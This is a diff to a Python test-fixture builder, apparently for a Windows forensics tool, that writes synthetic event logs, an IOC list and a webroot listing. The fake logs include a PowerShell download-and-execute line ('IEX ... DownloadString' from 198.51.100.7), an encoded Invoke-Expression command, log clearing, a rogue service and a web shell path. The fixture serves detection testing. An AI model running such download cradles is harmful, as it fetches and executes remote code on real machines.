@@ -55,7 +55,50 @@ def build(root):
     w(os.path.join(root, 'errors.txt'), '')
     w(os.path.join(root, 'skipped_big.txt'), '')
     w(os.path.join(root, 'sampling.txt'), '')
-    w(os.path.join(root, 'meta', 'ioc.txt'), '192.0.2.2\nevil-scan\nEvil-Agent\n')
+    w(os.path.join(root, 'meta', 'ioc.txt'), '192.0.2.2\nevil-scan\nEvil-Agent\n203.0.113.9\n198.51.100.7\n')
+    # ---- evtx_txt（M15 导出的事件 XML）与 webroot_recent.csv（M14）
+    ns = "http://schemas.microsoft.com/win/2004/08/events/event"
+    def ev_xml(prov, eid, utc, chan, datas):
+        ds = ''.join("<Data Name='%s'>%s</Data>" % (k, v) for k, v in datas)
+        return ("<Event xmlns='%s'><System><Provider Name='%s'/><EventID>%s</EventID><Level>0</Level>"
+                "<TimeCreated SystemTime='%s'/><EventRecordID>1</EventRecordID><Channel>%s</Channel>"
+                "<Computer>FS01</Computer><Security UserID='S-1-5-18'/></System>"
+                "<EventData>%s</EventData></Event>" % (ns, prov, eid, utc, chan, ds))
+    sec = [
+        ev_xml('Microsoft-Windows-Security-Auditing', '4624', '2026-11-26T02:00:00.000Z', 'Security',
+               [('TargetUserName', 'Administrator'), ('LogonType', '10'), ('IpAddress', '203.0.113.9'), ('WorkstationName', 'ATTACK')]),
+        ev_xml('Microsoft-Windows-Security-Auditing', '4625', '2026-11-26T03:00:00.000Z', 'Security',
+               [('TargetUserName', 'admin'), ('LogonType', '3'), ('IpAddress', '203.0.113.10'), ('SubStatus', '0xc000006d')]),
+        ev_xml('Microsoft-Windows-Security-Auditing', '4688', '2026-11-26T04:00:00.000Z', 'Security',
+               [('SubjectUserName', 'alice'), ('NewProcessName', 'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe'),
+                ('CommandLine', 'powershell.exe -NoProfile -enc SQBFAFgA -Command Invoke-Expression'), ('ParentProcessName', 'C:\\Windows\\System32\\cmd.exe')]),
+        ev_xml('Microsoft-Windows-Security-Auditing', '1102', '2026-11-26T05:00:00.000Z', 'Security',
+               [('SubjectUserName', 'alice')]),
+        ev_xml('Microsoft-Windows-Security-Auditing', '4624', '2026-11-29T02:00:00.000Z', 'Security',
+               [('TargetUserName', 'late-user'), ('LogonType', '3'), ('IpAddress', '203.0.113.99')]),
+    ]
+    sysx = [
+        ev_xml('Service Control Manager', '7045', '2026-11-26T06:00:00.000Z', 'System',
+               [('ServiceName', 'EvilSvc'), ('ImagePath', 'C:\\Users\\Public\\svc.exe'), ('ServiceType', 'user mode service'), ('StartType', 'auto start'), ('AccountName', 'LocalSystem')]),
+    ]
+    psx = [
+        ev_xml('Microsoft-Windows-PowerShell', '4104', '2026-11-26T07:00:00.000Z', 'Microsoft-Windows-PowerShell/Operational',
+               [('MessageNumber', '1'), ('MessageTotal', '1'), ('ScriptBlockText', 'IEX (New-Object Net.WebClient).DownloadString("http://198.51.100.7/a.ps1")'), ('Path', '')]),
+        ev_xml('Microsoft-Windows-PowerShell', '4104', '2026-11-25T07:00:00.000Z', 'Microsoft-Windows-PowerShell/Operational',
+               [('MessageNumber', '1'), ('MessageTotal', '1'), ('ScriptBlockText', 'IEX (New-Object Net.WebClient).DownloadString("http://198.51.100.7/out-of-window.ps1")'), ('Path', '')]),
+    ]
+    w(os.path.join(root, 'evtx_txt', 'Security.xml'), '\n'.join(sec) + '\n')
+    w(os.path.join(root, 'evtx_txt', 'System.xml'), '\n'.join(sysx) + '\n')
+    w(os.path.join(root, 'evtx_txt', 'Microsoft_Windows_PowerShell_Operational.xml'), '\n'.join(psx) + '\n')
+    w(os.path.join(root, 'evtx_txt_info.txt'), 'Channel,File,Events,Cap,Window,Status,Note\n'
+      'Security,Security.xml,5,20000,...,OK,\nSystem,System.xml,1,20000,...,OK,\n')
+    w(os.path.join(root, 'webroot_recent.csv'), '\n'.join([
+        'Server,WebRoot,RelPath,Extension,Size,Mtime,Sha256,Flag',
+        'iis,C:\\inetpub\\wwwroot,uploads/shell.aspx,.aspx,1234,2026-11-26 10:00:00,abc123,SUSPICIOUS_NAME',
+        'iis,C:\\inetpub\\wwwroot,index.html,.html,100,2026-10-01 10:00:00,,',
+    ]) + '\n', 'utf-8-sig')
+    w(os.path.join(root, 'meta', 'web_paths.txt'), 'ROOT iis C:\\inetpub\\wwwroot (applicationHost.config)\n'
+      'COPIED_LOG nginx D:\\weblog\\access.log -> nginx\\logs\\access.log\n')
     return root
 
 if __name__ == '__main__':
